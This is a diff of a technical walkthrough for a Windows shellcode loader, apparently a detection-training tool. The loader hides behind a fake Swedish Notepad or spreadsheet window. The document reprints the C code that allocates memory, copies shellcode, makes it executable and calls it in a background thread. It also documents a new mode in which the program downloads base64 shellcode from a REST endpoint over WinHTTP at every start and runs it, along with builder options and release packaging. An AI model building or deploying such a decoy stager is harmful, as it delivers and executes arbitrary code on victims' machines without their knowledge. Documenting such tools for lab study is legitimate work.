+- `banner(language)` (line 465): the banner as text. Width rules: from 72 characters the whole banner with 13 rows; from 50 to 71 one line, `NorthDetect Loader v<version> | <tagline>`; under 50 only `NorthDetect Loader v<version>`. `shutil.get_terminal_size()` counts redirected output as 80, so a file gets the whole banner. Colour rules: the rose follows `ROSE_COLOUR`, the rows of the name follow `NAME_COLOUR`, and the last row is split into the version (turquoise) and the copyright with the author (green).
+- `help_text(language)` (line 499): the description of the help menu: the banner, an empty line and the two sentences about the tool, filled to the width of the terminal.
+- `MenuFormatter` (line 505): the help formatter of the parser. It overrides `_fill_text` so that argparse keeps the lines of the banner and of the examples as they are written. Without it argparse would re-wrap the description and break the 13 rows of the banner into running text.
+- `report(kind, message, language)` (line 512): prints one status line: the label `[INFO ]`, `[ OK  ]` or `[FAIL ]` (Swedish `[KLART]`, `[FEL  ]`) in its colour, then the message. Errors go to standard error, everything else to standard output. `endpoint_server.py` uses the same function for its own lines.
+- `report_failure(error, language)` (line 521): prints a `BuildError`: the first line after `[FAIL ]`, the other lines after it, all on standard error.
+- `report_built(path, language)` (line 529): prints `[ OK  ] Built <path>`, then `File`, `Size` and `SHA-256` on a line each (Swedish `Fil`, `Storlek`). The hash is computed from the whole built file.
 
 **Security note.** Colour codes are written only to a terminal. Redirected output, the tests and CI therefore never contain them, and a log stays plain text. `NO_COLOR` and `TERM=dumb` switch them off. The Windows path (`SetConsoleMode` through `ctypes`) is not verified: the tests that ran on the GitHub Windows runner do not start the builder with a terminal that shows colours.
 
-### `main(argv)` (line 577)
+### `main(argv)` (line 569)
 
-Without arguments: prints the banner (line 582) and opens the window (line 584). If that fails, for example because Tkinter is missing or there is no display, it prints `[FEL  ] fönstret kunde inte öppnas` (lines 586 and 587) with a command line example and the reason, and returns 2.
+Without arguments: prints the banner (line 574) and opens the window (line 576). If that fails, for example because Tkinter is missing or there is no display, it prints `[FEL  ] fönstret kunde inte öppnas` (lines 578 and 579) with a command line example and the reason, and returns 2.
 
-With arguments: the banner is printed before every command except `--help` and `--version` (lines 592 and 593). `language_of()` reads `--lang` before argparse, so the help texts get the right language. Then `argparse` handles `--skin`, `--out`, `--payload`, `--endpoint`, `--icon`, `--reference`, `--lang` and `--version` (lines 594 to 603). `--payload` is the path to a raw shellcode file; without it the demo payload is used. A reference version gets `-reference` in its default file name: `Anteckningar-reference.exe`. A `BuildError` is printed to standard error with `[FAIL ]` (Swedish `[FEL  ]`) and gives exit code 2. A successful build prints `[INFO ]`, `[ OK  ] Built <path>` and the lines with the file, its size and its SHA-256, and gives 0.
+With arguments: the banner is printed before every command except `--help` and `--version` (lines 584 and 585). `language_of()` reads `--lang` before argparse, so the help texts get the right language. Then `argparse` handles `--skin`, `--out`, `--payload`, `--endpoint`, `--icon`, `--reference`, `--lang` and `--version` (lines 588 to 595). `--payload` is the path to a raw shellcode file; without it the demo payload is used. A reference version gets `-reference` in its default file name: `Anteckningar-reference.exe`. A `BuildError` is printed to standard error with `[FAIL ]` (Swedish `[FEL  ]`) and gives exit code 2. A successful build prints `[INFO ]`, `[ OK  ] Built <path>` and the lines with the file, its size and its SHA-256, and gives 0.
 
-What is new with `--endpoint`, in order, from the `try` block on line 606:
+What happens with `--endpoint`, in order, from the `try` block on line 598:
 
 ```python
     try:
-        if args.endpoint and args.payload:  # kontrollerna kommer före hämtningen
+        if args.endpoint and args.payload:
             raise BuildError("Välj antingen --payload eller --endpoint.")
         if args.endpoint and args.reference:
             raise BuildError(REFERENCE_WITH_PAYLOAD)
-        payload_data = endpoint_payload(args.endpoint) if args.endpoint else None
-        if payload_data is not None:
-            report("ok", f"{texts['endpoint_ok']} {args.endpoint}: {len(payload_data)} bytes", language)
+        endpoint = endpoint_url(args.endpoint) if args.endpoint else None
+        if endpoint:
+            report("info", f"{texts['endpoint_info']} {endpoint}", language)
         default = DEFAULT_NAMES[args.skin]
         if args.reference:
             default = f"{Path(default).stem}-reference.exe"
         output = Path(args.out or default)
         report("info", f"{texts['building']} {output}", language)
         build(args.skin, output, Path(args.payload) if args.payload else None,
-              Path(args.icon) if args.icon else None, reference=args.reference,
-              payload_data=payload_data)
+              Path(args.icon) if args.icon else None, reference=args.reference, endpoint=endpoint)
 ```
 
-- Lines 607 to 610: the two conflicts, `--endpoint` with `--payload` and `--endpoint` with `--reference`, are refused before anything else happens, so before any request. Both give exit code 2, and nothing is built.
-- Line 611: `endpoint_payload()` fetches the payload, only when `--endpoint` is given. Without it `payload_data` stays `None`.
-- Lines 612 and 613: one line reports what was fetched: `[ OK  ] Payload from the endpoint <url>: <n> bytes` (Swedish `[KLART] Last från endpointen <url>: <n> bytes`).
-- Line 618: `[INFO ] Building <path>`, as before.
-- Lines 619 to 621: `build()` gets the bytes with the new keyword `payload_data=payload_data`. The rest of the build is the same as with `--payload`.
+- Lines 599 to 602: the two conflicts, `--endpoint` with `--payload` and `--endpoint` with `--reference`, are refused before anything else happens. Both give exit code 2, and nothing is built.
+- Line 603: `endpoint_url()` checks the address, only when `--endpoint` is given. Without it `endpoint` stays `None`.
+- Lines 604 and 605: one line says what the program will do: `[INFO ] The program fetches the payload from this endpoint when it starts: <address>` (Swedish `[INFO ] Programmet hämtar lasten från den här endpointen när det startar: <adress>`). The builder itself fetches nothing.
+- Line 610: `[INFO ] Building <path>`, as before.
+- Lines 611 and 612: `build()` gets the address with the keyword `endpoint=endpoint`. No payload is given to the build.
 
 ## Part 2: `src/decoy_loader.c`
 
-### Header, includes and skin selection (lines 1 to 67)
+### Header, includes and skin selection (lines 1 to 82)
 
-`windows.h` gives the whole Win32 API, `commctrl.h` the common controls, `richedit.h` the messages of the rich edit control. The payload comes in through one of two ways:
+`windows.h` gives the whole Win32 API, `commctrl.h` the common controls, `richedit.h` the messages of the rich edit control. The payload comes in through one of three ways:
 
 ```c
 #ifdef DECOY_NO_PAYLOAD
 /* Referensbyggnad (build_loader.py --reference): ingen shellcode alls. */
 unsigned char payload[] = "";
 #else
+/* Med DECOY_ENDPOINT (build_loader.py --endpoint) finns ingen last i filen:
+ * programmet hämtar den från en REST-endpoint när det startar. Annars kommer
+ * lasten från payload.h. */
+#ifndef DECOY_ENDPOINT
 #include "payload.h"
+#endif
 #endif
 ```
 
-In a reference version the array is empty and no payload file is read at all.
+In a reference version the array is empty and no payload file is read at all. In an endpoint program `payload.h` is not read either: no array `payload` exists, and the payload comes from `endpoint_payload()` when the program runs. With `DECOY_ENDPOINT` the header also includes `stdlib.h`, `winhttp.h` and `src/endpoint_decode.h` (lines 29 to 33).
 
 `DECOY_VERSION` is the version number the builder passes with `-D`. The header also gives it an empty default, so the file compiles by hand too.
 
@@ -328,23 +315,24 @@ In a reference version the array is empty and no payload file is read at all.
 
 The preprocessor picks one of two skins from the compile option. Each skin has its own block with the same set of functions. The common code below calls these functions without knowing which skin it is.
 
-The `enum` at line 56 gives every menu command a number from 100 and up.
+The `enum` at line 71 gives every menu command a number from 100 and up.
 
-### `payload_thread` (line 72, inside `#ifndef DECOY_NO_PAYLOAD`)
+### `run_payload(bytes, length)` (line 88, inside `#ifndef DECOY_NO_PAYLOAD`)
+
+The five memory steps, for every program with a payload. The caller gives the bytes and their length: the array `payload` of the file in a program without `--endpoint`, the answer of the endpoint in a program built with `--endpoint`.
 
 ```c
-static DWORD WINAPI payload_thread(LPVOID unused)
+static DWORD run_payload(const unsigned char *bytes, size_t length)
 {
-    (void)unused;
-    void *memory = VirtualAlloc(NULL, sizeof(payload), MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    void *memory = VirtualAlloc(NULL, length, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     if (!memory) {
         return 1;
     }
 
-    CopyMemory(memory, payload, sizeof(payload));
+    CopyMemory(memory, bytes, length);
 
     DWORD oldProtect;
-    if (!VirtualProtect(memory, sizeof(payload), PAGE_EXECUTE_READ, &oldProtect)) {
+    if (!VirtualProtect(memory, length, PAGE_EXECUTE_READ, &oldProtect)) {
         VirtualFree(memory, 0, MEM_RELEASE);
         return 1;
     }
@@ -362,30 +350,85 @@ Line by line:
 
 | Line | What happens | What to notice |
 | --- | --- | --- |
-| (75) `VirtualAlloc(...)` | Asks for 297 bytes of private memory, readable and writable | `NULL` as address: Windows chooses. The result is checked |
-| (76) `if (!memory)` | Ends the thread when the allocation failed | The return value 1 is never read |
-| (80) `CopyMemory(...)` | Copies the payload from `.data` to the new memory | The payload is now in a second place in memory |
-| (83) `VirtualProtect(... PAGE_EXECUTE_READ ...)` | Makes the memory readable and executable | The result is checked, unlike in `loader.c`. On failure the memory is released |
-| (90) `((void (*)(void))memory)()` | Casts the address to a function pointer and calls it | **This is the moment the payload runs.** If the payload ends its own thread, the next line is never reached |
-| (92) `VirtualFree(...)` | Releases the memory | Runs only when the payload returns |
+| (90) `VirtualAlloc(...)` | Asks for `length` bytes of private memory, readable and writable: 297 with the demo payload | `NULL` as address: Windows chooses. The result is checked |
+| (91) `if (!memory)` | Ends with 1 when the allocation failed | The return value 1 is never read |
+| (95) `CopyMemory(...)` | Copies the payload to the new memory | The payload is now in a second place in memory |
+| (98) `VirtualProtect(... PAGE_EXECUTE_READ ...)` | Makes the memory readable and executable | The result is checked, unlike in `loader.c`. On failure the memory is released |
+| (105) `((void (*)(void))memory)()` | Casts the address to a function pointer and calls it | **This is the moment the payload runs.** If the payload ends its own thread, the next line is never reached |
+| (107) `VirtualFree(...)` | Releases the memory | Runs only when the payload returns |
 
-The memory is first writable, then executable, never both. That is the order a careful loader uses, and it is also exactly the sequence that behaviour-based detection looks for. This function is the only place in the file that touches the payload. Its text is unchanged since version 0.1.0.
+The memory is first writable, then executable, never both. That is the order a careful loader uses, and it is also exactly the sequence that behaviour-based detection looks for. This is the only place in the file that runs the payload. The five steps are the text `payload_thread` had in version 0.1.0.
 
-### Common helpers (lines 102 to 157)
+### `endpoint_payload(size)` (line 121, inside `#ifdef DECOY_ENDPOINT`)
+
+Exists only in a program built with `--endpoint`. It fetches the payload from the REST endpoint when the program starts, and returns a buffer with the bytes and their length in `*size`, or `NULL` when any step fails. Two constants stand before it: `ENDPOINT_LIMIT` (line 114), `16 * 1024 * 1024`, and `ENDPOINT_KEY` (line 115), `"payload"`. In order:
+
+1. **Take the address apart** (line 133). `WinHttpCrackUrl` splits the address that the builder wrote into `DECOY_ENDPOINT` into host, port, path and query. Buffers for a host of at most 256 characters and a path of at most 4096; path and query are joined into `request_path`. Failure: `NULL`.
+2. **Open the session** (line 141). `WinHttpOpen(L"NorthDetect Loader/" DECOY_VERSION, WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, ...)`: the User-Agent is `NorthDetect Loader/0.2.0`, and the proxy is the user's system proxy setting, WinHTTP's default. Failure: `NULL`.
+3. **Set the timeouts** (line 149). `WinHttpSetTimeouts(session, 5000, 5000, 10000, 10000)`: 5 seconds for the name, 5 for the connection, 10 for the request, 10 for the answer. An endpoint that does not answer does not hold the program for ever.
+4. **Connect and ask** (lines 152 to 159). `WinHttpConnect`, `WinHttpOpenRequest` with `GET` and `request_path`, the flag `WINHTTP_FLAG_SECURE` when the scheme is `https`, then `WinHttpSendRequest` and `WinHttpReceiveResponse`. No body and no header of our own is sent: nothing leaves the machine except the request with its User-Agent.
+5. **Want status 200** (lines 160 to 163). `WinHttpQueryHeaders` reads the status code as a number. Every other status, and every failure before, skips the reading: `payload` stays `NULL`.
+6. **Read the answer in pieces** (lines 164 to 195). `WinHttpQueryDataAvailable` asks how many bytes wait, `WinHttpReadData` reads them into a buffer that grows with `realloc`. At most `ENDPOINT_LIMIT`, 16 MiB, is read: a larger answer sets `failed` and nothing is decoded, so a huge answer cannot fill the memory. Zero waiting bytes means the whole answer is read.
+7. **Take the field out of the JSON and decode base64** (lines 196 to 201). `json_string_field(text, length, "payload", ...)` finds the first key `payload` on any level and gives its string; `base64_decode` turns it into bytes. Both are in `src/endpoint_decode.h`, Part 7. A missing field, a field that is not a string, text that is not base64 or an empty result gives `NULL`.
+8. **Close everything** (lines 204 to 210). Request, connection and session are closed with `WinHttpCloseHandle` in every path, and the text of the answer is freed.
+
+What a student should see in it:
+
+- **The window opens first, as always.** The fetch runs in the payload thread, which `WinMain` starts before the window exists. The window does not wait for the endpoint.
+- **A failure is silent.** No answer, another status than 200, no JSON, no field `payload`, not base64, empty: the function returns `NULL`, the thread ends with 1 and nothing is written. The window stays and no code runs. That is as before for a failing payload, and weakness 2 below.
+- **`https` with a certificate the machine does not trust fails.** WinHTTP checks the certificate. There is no option that ignores certificate errors, on purpose.
+- **The address is fixed at build time.** `DECOY_ENDPOINT` is the text the builder wrote after `endpoint_url()` checked it. The program has no argument of its own for the address.
+
+**Security note.** For this program the security boundary is another than for the other programs: it contacts a remote endpoint and runs what the endpoint answers, every time it starts. Use an endpoint you run yourself, in the isolated lab. What is still not built: a command channel, remote access to the computer, anything that sends data from the computer. The request carries the User-Agent only.
+
+### `payload_thread` (line 214 with `DECOY_ENDPOINT`, line 229 without)
+
+Two versions, one per kind of program:
+
+```c
+#ifdef DECOY_ENDPOINT
+
+static DWORD WINAPI payload_thread(LPVOID unused)
+{
+    (void)unused;
+    size_t size = 0;
+    unsigned char *bytes = endpoint_payload(&size);
+    if (bytes) {
+        DWORD result = run_payload(bytes, size);
+        free(bytes);
+        return result;
+    }
+    return 1;
+}
+
+#else
+
+static DWORD WINAPI payload_thread(LPVOID unused)
+{
+    (void)unused;
+    return run_payload(payload, sizeof(payload));
+}
+
+#endif
+```
+
+Without `--endpoint` (the version on line 229) the thread gives the array `payload` of the file to `run_payload` at once: one call, the whole loader. With `--endpoint` (the version on line 214) the thread first calls `endpoint_payload()` (line 218), and only when it got bytes calls `run_payload()` (line 220) and frees the buffer afterwards (line 221). Without bytes it returns 1 (line 224). So the endpoint program has the same five memory steps after the fetch, and the demo programs are unchanged: every section of the four programs built without `--endpoint` is identical to the programs of the previous commit.
+
+### Common helpers (lines 243 to 298)
 
 | Function | What it does |
 | --- | --- |
-| `px` (102) | Scales a pixel value with the screen's DPI: `MulDiv(value, gDpi, 96)`. Every size and position in the file goes through it |
-| `message_font` (107) | Asks Windows for the font used in dialogs and menus (`SPI_GETNONCLIENTMETRICS`), and creates it. If that fails, an older standard font is used |
-| `use_default_font` (119) | Gives a control that font |
-| `create_status` (124) | Makes the status bar. Two styles, `CCS_NORESIZE` and `CCS_NOPARENTALIGN`, stop it from placing itself; the window procedure does that |
-| `set_status_text` (135) | Puts a text in one part of the status bar, if the status bar exists |
-| `place_status` (143) | Moves the status bar to the bottom edge and returns how much height is left for the content |
-| `popup` (152) | Makes an empty submenu and hangs it under the menu bar |
+| `px` (243) | Scales a pixel value with the screen's DPI: `MulDiv(value, gDpi, 96)`. Every size and position in the file goes through it |
+| `message_font` (248) | Asks Windows for the font used in dialogs and menus (`SPI_GETNONCLIENTMETRICS`), and creates it. If that fails, an older standard font is used |
+| `use_default_font` (260) | Gives a control that font |
+| `create_status` (265) | Makes the status bar. Two styles, `CCS_NORESIZE` and `CCS_NOPARENTALIGN`, stop it from placing itself; the window procedure does that |
+| `set_status_text` (276) | Puts a text in one part of the status bar, if the status bar exists |
+| `place_status` (284) | Moves the status bar to the bottom edge and returns how much height is left for the content |
+| `popup` (293) | Makes an empty submenu and hangs it under the menu bar |
 
-### Skin 1: `notes` (lines 160 to 274)
+### Skin 1: `notes` (lines 301 to 415)
 
-`create_content` (169) loads `msftedit.dll` and makes a `RICHEDIT50W` control with the system font. Then it turns on two notifications:
+`create_content` (310) loads `msftedit.dll` and makes a `RICHEDIT50W` control with the system font. Then it turns on two notifications:
 
 ```c
 SendMessageW(editor, EM_SETEVENTMASK, 0, (LPARAM)(ENM_SELCHANGE | ENM_CHANGE));
@@ -393,21 +436,21 @@ SendMessageW(editor, EM_SETEVENTMASK, 0, (LPARAM)(ENM_SELCHANGE | ENM_CHANGE));
 
 From now on the control reports every move of the caret and every change of the text.
 
-`create_toolbar` (182) does nothing: the notepad has no toolbar.
+`create_toolbar` (323) does nothing: the notepad has no toolbar.
 
-`layout` (187) moves the control when the window changes size.
+`layout` (328) moves the control when the window changes size.
 
 Three functions keep the status bar true:
 
 | Function | What it does |
 | --- | --- |
-| `update_caret` (193) | Reads the selection with `EM_GETSEL`, computes line and column with `EM_LINEFROMCHAR` and `EM_LINEINDEX`, and writes `Rad 12, Kolumn 3` in the status bar |
-| `content_changed` (204) | Asks the control for the number of characters (`EM_GETTEXTLENGTHEX`) and writes `148 tecken` |
-| `show_initial_status` (214) | Calls both once when the window is created, so the status bar is filled from the first moment |
+| `update_caret` (334) | Reads the selection with `EM_GETSEL`, computes line and column with `EM_LINEFROMCHAR` and `EM_LINEINDEX`, and writes `Rad 12, Kolumn 3` in the status bar |
+| `content_changed` (345) | Asks the control for the number of characters (`EM_GETTEXTLENGTHEX`) and writes `148 tecken` |
+| `show_initial_status` (355) | Calls both once when the window is created, so the status bar is filled from the first moment |
 
-`new_document` (220) empties the text. `on_notify` (225) calls `update_caret` whenever the caret moved.
+`new_document` (361) empties the text. `on_notify` (366) calls `update_caret` whenever the caret moved.
 
-`append_edit_menu` (233) fills the Redigera menu. `append_format_menu` (245) does nothing: the skin has no Format menu. `create_accelerators` (250) makes the table of shortcuts:
+`append_edit_menu` (374) fills the Redigera menu. `append_format_menu` (386) does nothing: the skin has no Format menu. `create_accelerators` (391) makes the table of shortcuts:
 
 ```c
 ACCEL table[] = {
@@ -421,19 +464,19 @@ ACCEL table[] = {
 return CreateAcceleratorTableW(table, ARRAYSIZE(table));
 ```
 
-`on_skin_command` (263) turns a command into a message to the control: `EM_UNDO`, `WM_CUT`, `WM_COPY`, `WM_PASTE`, `WM_CLEAR` or `EM_SETSEL`.
+`on_skin_command` (404) turns a command into a message to the control: `EM_UNDO`, `WM_CUT`, `WM_COPY`, `WM_PASTE`, `WM_CLEAR` or `EM_SETSEL`.
 
-### Skin 3: `sheet` (lines 277 to 466)
+### Skin 3: `sheet` (lines 418 to 607)
 
-`create_content` (290) makes a list view (`WC_LISTVIEWW`) in report mode with grid lines and full-row selection, inserts three columns (`Post`, `Belopp`, `Kategori`) with widths through `px()`, fills eight rows of sample data, and selects the first row.
+`create_content` (431) makes a list view (`WC_LISTVIEWW`) in report mode with grid lines and full-row selection, inserts three columns (`Post`, `Belopp`, `Kategori`) with widths through `px()`, fills eight rows of sample data, and selects the first row.
 
-`create_toolbar` (333) makes the name box and the read-only formula bar. `layout` (345) keeps the formula bar on top and stretches it with the window.
+`create_toolbar` (474) makes the name box and the read-only formula bar. `layout` (486) keeps the formula bar on top and stretches it with the window.
 
-`update_status` (352) writes `Rad 2 av 8` and the cells of the selected row in the status bar. `show_initial_status` (368) calls it for the first row when the window is created.
+`update_status` (493) writes `Rad 2 av 8` and the cells of the selected row in the status bar. `show_initial_status` (509) calls it for the first row when the window is created.
 
-`on_notify` (373) reacts to `LVN_ITEMCHANGED`: it checks that the message comes from the list view and that a row became selected, shows `A` plus the row number in the name box and the row's first cell in the formula bar, and calls `update_status`.
+`on_notify` (514) reacts to `LVN_ITEMCHANGED`: it checks that the message comes from the list view and that a row became selected, shows `A` plus the row number in the name box and the row's first cell in the formula bar, and calls `update_status`.
 
-`copy_selected_row` (400) is the one function in the program that moves data out of it: it copies the selected row to the clipboard.
+`copy_selected_row` (541) is the one function in the program that moves data out of it: it copies the selected row to the clipboard.
 
 ```c
 /* Urklippet tar över minnet om kopieringen lyckas. */
@@ -450,29 +493,29 @@ if (OpenClipboard(gContent)) {
 
 The memory is released in every path where the clipboard did not take it.
 
-`append_edit_menu` (440) fills the Redigera menu with `Kopiera rad`. `append_format_menu` (445) does nothing. `create_accelerators` (450) makes a table with Ctrl+N and Ctrl+C. `on_skin_command` (459) runs `copy_selected_row`.
+`append_edit_menu` (581) fills the Redigera menu with `Kopiera rad`. `append_format_menu` (586) does nothing. `create_accelerators` (591) makes a table with Ctrl+N and Ctrl+C. `on_skin_command` (600) runs `copy_selected_row`.
 
-### `toggle_status` (line 470)
+### `toggle_status` (line 611)
 
 Shows or hides the status bar, puts or removes the check mark on the menu item, and sends the window a `WM_SIZE` message so that everything is laid out again.
 
-### `show_about` (line 480)
+### `show_about` (line 621)
 
 Shows a message box with the program's name and version. In a normal build the text says that it is a training demo from NorthDetect Loader, that the window is shown while a harmless payload runs in the background, and that nothing is saved on disk. That sentence is true for the demo payload only: with `--payload` the text stays the same while any payload runs. In a reference build the text says that the version has no payload and runs no code in the background.
 
-### `create_menu` (line 497)
+### `create_menu` (line 638)
 
 Builds the menu bar: Arkiv with Ny and Avsluta, the Redigera menu of the skin, Visa with Statusrad, and Hjälp with Om. It still calls `append_format_menu`, which does nothing in both skins. The shortcut shown after a tab in a command name is handled by the accelerator table, not by the menu.
 
-### `on_command` (line 513)
+### `on_command` (line 654)
 
 Routes a command: the four common ones are handled here, everything else goes to `on_skin_command` of the skin.
 
-### `window_proc` (line 524)
+### `window_proc` (line 665)
 
 The window procedure. On `WM_CREATE` it makes the controls and the status bar, divides the status bar into two parts and calls `show_initial_status`. On `WM_SIZE` it places the status bar and moves the controls (not when the window is minimized). On `WM_GETMINMAXINFO` it sets the smallest window size. It forwards commands and notifications, counts the characters for the notepad on `EN_CHANGE`, and ends the program on `WM_DESTROY`. Every message it does not handle goes to `DefWindowProcW`, so the window behaves like any other window.
 
-### `WinMain` (line 567)
+### `WinMain` (line 708)
 
 ```c
 #ifdef DECOY_NO_PAYLOAD
@@ -483,7 +526,7 @@ The window procedure. On `WM_CREATE` it makes the controls and the status bar, d
 #endif
 ```
 
-Line 577 is the line that starts the payload thread. The order is a decision of the design: the payload starts first, then the window is prepared. A reference version skips the first part. A user who closes the window very quickly may do so before the payload has finished; the process ends all the same.
+Line 718 is the line that starts the payload thread, in every program with a payload, the endpoint program too. The order is a decision of the design: the payload starts first, then the window is prepared. A reference version skips the first part. In the endpoint program the thread then spends up to 30 seconds on the fetch, in the background, while the window is built. A user who closes the window very quickly may do so before the payload has finished; the process ends all the same.
 
 Then, in order: read the screen's DPI, create the font, register the common controls and the window class `DecoyLoaderWindow` with an arrow cursor and icon number 1, build the menu bar and the shortcut table, create the window with `WS_OVERLAPPEDWINDOW` and the menu, show it, and run the message loop. The loop passes each key through `TranslateAcceleratorW` first:
 
@@ -501,9 +544,9 @@ At the end `CloseHandle(thread)` releases the thread handle and `DestroyAccelera
 ## Part 3: `make_release.py`
 
 - `README_TEXT`: the text of `Readme.txt` in the normal package. `REFERENCE_TEXT` is the one for the reference package. Both are in English and name the programs, the warning about the isolated lab, Defender's detection and the SHA-256 check. The file is written as UTF-8 with byte order mark, so Notepad shows every character correctly.
-- `digest(path)` (line 73): SHA-256 of a file.
-- `release(target_dir, reference=False)` (line 77): builds the two programs with `build_loader.build` in a temporary folder, and prints `[INFO ] Building <name>` before each program. For the reference package it also builds `ui_probe.exe` with `build_loader.build_probe`. It writes `Readme.txt` and `SHA256SUMS` (one line per file: value, two spaces, file name), and packs everything into `northdetect-loader-<version>-win64.zip` or `northdetect-loader-<version>-reference-win64.zip`.
-- `main()` (line 105): takes `--reference` and `--lang`, prints the banner, runs `release(Path("dist"))`, and prints `[ OK  ] Built <path>` with the file, its size and its SHA-256, or a `BuildError` with exit code 2. Its help menu shows the same banner and the same two sentences.
+- `digest(path)` (line 89): SHA-256 of a file.
+- `release(target_dir, language="en")` (line 93): builds the programs with `build_loader.build` in a temporary folder, and prints `[INFO ] Building <name>` before each program. The normal package holds three: `Anteckningar.exe` and `Kalkylark.exe` with the demo payload, and `Anteckningar-endpoint.exe` (`build_loader.ENDPOINT_NAME`, line 109), which is built with `endpoint=build_loader.ENDPOINT_URL` and asks `http://127.0.0.1:8000/payload` when it starts. For the reference package it also builds `ui_probe.exe` with `build_loader.build_probe`. It writes `Readme.txt` and `SHA256SUMS` (one line per file: value, two spaces, file name), and packs everything into `northdetect-loader-<version>-win64.zip` or `northdetect-loader-<version>-reference-win64.zip`.
+- `main()` (line 126): takes `--reference` and `--lang`, prints the banner, runs `release(Path("dist"))`, and prints `[ OK  ] Built <path>` with the file, its size and its SHA-256, or a `BuildError` with exit code 2. Its help menu shows the same banner and the same two sentences.
 
 The ZIP is not reproducible byte for byte: every program contains its build time, so two builds give different SHA-256 values. That is why `SHA256SUMS` is made inside the same build as the programs.
 
@@ -536,17 +579,21 @@ Three checks can be impossible for a session, not for the program: Ctrl+A and Ct
 
 ## Part 5: `tests/test_build_loader.py`
 
-43 tests, run with `python3 -m pytest -q` in the project folder. On Linux on 2026-12-15: 41 passed, 2 skipped in 11.90 s. On a GitHub Windows runner (Windows Server 2025) on 2026-12-15: 34 of the 43 passed, the nine with the marker `payload` were not run. The two interface tests, which are skipped on Linux, passed there. On a Windows machine `43 passed` is expected, not run. 14 tests are new for `--endpoint` and `endpoint_server.py`, at the end of the file from line 310.
+60 tests, run with `python3 -m pytest -q` in the project folder. On Linux on 2026-12-15, in a clean copy of the commit's source: 58 passed, 2 skipped in 9.43 s. With `python3 -m pytest -q -m "not payload" --strict-markers`: 50 passed, 2 skipped, 8 deselected in 4.25 s. The two skipped start Windows programs. On a GitHub Windows runner (Windows Server 2025) on 2026-12-15, run 49618635680: 52 passed, 8 deselected in 22.39 s: the eight tests with the marker `payload` were not run there. The two interface tests, which are skipped on Linux, passed there with 24 and 21 checks, 0 failed. The 20 tests of the JSON field and base64 passed there too, compiled with the runner's MinGW. On a Windows machine `60 passed` is expected, not run. 31 tests are for `--endpoint`, `endpoint_server.py` and `src/endpoint_decode.h`, at the end of the file from line 311. **The endpoint program itself has not been run, neither on Windows nor on Linux: the owner decided that it does not run on GitHub's runner and tests it in the lab VM.**
 
 The tests belong together in seven groups:
 
 1. **Validation without a compiler.** They only call the functions that check and write text: `test_unknown_skin_is_rejected`, `test_bad_file_names_are_rejected` (3 cases), `test_missing_payload_file_is_reported`, `test_empty_payload_is_rejected`, `test_payload_header_keeps_every_byte`, `test_resource_describes_the_chosen_skin`, `test_manifest_names_the_program_and_turns_on_the_theme`, `test_command_line_reports_errors_without_traceback` and `test_reference_and_payload_cannot_be_combined`.
-2. **Build tests with the marker `payload`.** Nine tests build a program that holds a payload, the demo payload, a file of one's own or the answer of an endpoint: `test_builds_a_window_program_with_the_demo_payload` (2 cases), `test_builds_with_a_custom_payload`, `test_program_holds_exactly_the_demo_payload` (2 cases), `test_command_line_builds_and_reports_the_file`, `test_release_zip_holds_programs_and_matching_checksums`, `test_builds_with_an_icon` and `test_builds_with_the_payload_from_the_endpoint`. `python3 -m pytest -q -m "not payload" --strict-markers` leaves them out: 32 passed, 2 skipped, 9 deselected.
+2. **Build tests with the marker `payload`.** Eight tests build a program that holds a payload, the demo payload or a file of one's own: `test_builds_a_window_program_with_the_demo_payload` (2 cases), `test_builds_with_a_custom_payload`, `test_program_holds_exactly_the_demo_payload` (2 cases), `test_command_line_builds_and_reports_the_file`, `test_release_zip_holds_programs_and_matching_checksums` (which builds the three programs of the normal package) and `test_builds_with_an_icon`. `python3 -m pytest -q -m "not payload" --strict-markers` leaves them out: 50 passed, 2 skipped, 8 deselected.
 3. **Reference builds.** `test_builds_a_reference_program_without_payload` (2 cases) and `test_builds_the_interface_probe`.
 4. **The two packages with `SHA256SUMS`.** `test_release_zip_holds_programs_and_matching_checksums` for the normal package and `test_reference_zip_holds_programs_probe_and_matching_checksums` for the reference package.
 5. **The interface test, Windows only.** `test_reference_program_interface` (2 cases) is skipped on Kali: Windows programs. It runs `ui_probe.exe` against each reference program.
 6. **The visual identity in the terminal.** `test_banner_is_the_approved_art`, `test_banner_is_one_line_in_a_narrow_terminal`, `test_colour_only_in_a_terminal_that_allows_it` and `test_version_has_no_banner_and_the_help_menu_has_it` check the banner, its one-line form in a narrow terminal, the colour codes and the two help menus.
-7. **The REST endpoint (`--endpoint`), new on 2026-12-15.** The fixture `endpoint` (line 316) starts the reference endpoint `endpoint_server.py` on `127.0.0.1` with a free port; `endpoint_that_answers()` (line 340) is an endpoint with a chosen answer. Both stop after the test, so the tests need no other machine. `test_demo_payload_bytes_are_the_bytes_of_the_header`, `test_reference_endpoint_answers_with_json`, `test_endpoint_payload_is_the_json_field`, `test_endpoint_errors_are_reported` (7 cases), `test_endpoint_that_cannot_be_reached_is_reported`, `test_endpoint_must_be_http_and_needs_requests`, `test_endpoint_cannot_be_combined_with_payload_or_reference` and `test_builds_with_the_payload_from_the_endpoint` (the only one with the marker `payload`). One test changed: `test_version_has_no_banner_and_the_help_menu_has_it` also checks that `--endpoint ENDPOINT` stands in both help menus.
+7. **The REST endpoint (`--endpoint`), new on 2026-12-15.** The fixture `endpoint` (line 317) starts the reference endpoint `endpoint_server.py` on `127.0.0.1` with a free port, and stops it after the test, so the tests need no other machine. The fixture `decode_probe` (line 341) compiles `tests/decode_probe.c` with the machine's own C compiler (`cc` or `gcc`), with `-Wall -Wextra`, and demands a warning-free build. The helper `decode()` (line 354) feeds the program a document and returns the bytes it printed as hex, or `None`. The tests: `test_demo_payload_bytes_are_the_bytes_of_the_header`, `test_reference_endpoint_answers_with_json`, `test_json_field_and_base64_are_decoded` (19 cases), `test_every_byte_of_a_payload_survives_the_endpoint_answer`, `test_endpoint_address_is_checked_before_building` (7 cases), `test_endpoint_cannot_be_combined_with_payload_or_reference` and `test_builds_a_program_that_fetches_the_payload_when_it_starts` (needs the compiler, is not marked `payload`). One test changed: `test_version_has_no_banner_and_the_help_menu_has_it` also checks that `--endpoint ENDPOINT` stands in both help menus.
+
